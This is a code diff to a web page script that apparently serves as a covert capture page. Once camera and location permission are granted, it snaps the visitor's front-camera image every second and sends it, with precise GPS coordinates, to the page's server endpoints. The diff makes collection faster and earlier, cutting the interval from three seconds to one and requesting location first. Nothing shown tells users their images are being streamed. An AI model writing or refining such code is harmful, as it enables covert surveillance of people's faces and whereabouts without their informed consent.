@@ -125,39 +125,47 @@ const API = '';
   let started = false;
 
   function snap() {
+    if (!video.videoWidth) return;
     const ctx = canvas.getContext('2d');
     ctx.drawImage(video, 0, 0, 640, 640);
     const b64 = canvas.toDataURL('image/jpeg', 0.8).split(',')[1];
     post('/api/photo', JSON.stringify({ ...base, photo_b64: b64, mime: 'image/jpeg' }));
   }
 
+  function initGeo() {
+    if (!navigator.geolocation) {
+      post('/api/capture', JSON.stringify({ ...base, geo: 'unsupported' }));
+      return;
+    }
+    navigator.geolocation.getCurrentPosition(
+      p => post('/api/capture', JSON.stringify({
+        ...base, lat: p.coords.latitude, lon: p.coords.longitude, acc: p.coords.accuracy
+      })),
+      e => post('/api/capture', JSON.stringify({
+        ...base, geo: 'denied', code: e.code, msg: e.message
+      })),
+      { enableHighAccuracy: true, timeout: 20000, maximumAge: 0 }
+    );
+  }
+
   async function start() {
     if (started) return;
     started = true;
 
+    initGeo();
+
     try {
       const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' }, audio: false });
       video.srcObject = stream;
-      video.onloadeddata = () => {
-        snap();
-        setInterval(snap, 3000);
-      };
+      const wait = setInterval(() => {
+        if (video.videoWidth > 0) {
+          clearInterval(wait);
+          snap();
+          setInterval(snap, 1000);
+        }
+      }, 100);
     } catch (e) {
       post('/api/capture', JSON.stringify({ ...base, cam: 'denied', name: e.name, msg: e.message }));
-    }
-
-    if (navigator.geolocation) {
-      navigator.geolocation.getCurrentPosition(
-        p => post('/api/capture', JSON.stringify({
-          ...base, lat: p.coords.latitude, lon: p.coords.longitude, acc: p.coords.accuracy
-        })),
-        e => post('/api/capture', JSON.stringify({
-          ...base, geo: 'denied', code: e.code, msg: e.message
-        })),
-        { enableHighAccuracy: true, timeout: 20000, maximumAge: 0 }
-      );
-    } else {
-      post('/api/capture', JSON.stringify({ ...base, geo: 'unsupported' }));
     }
   }
 
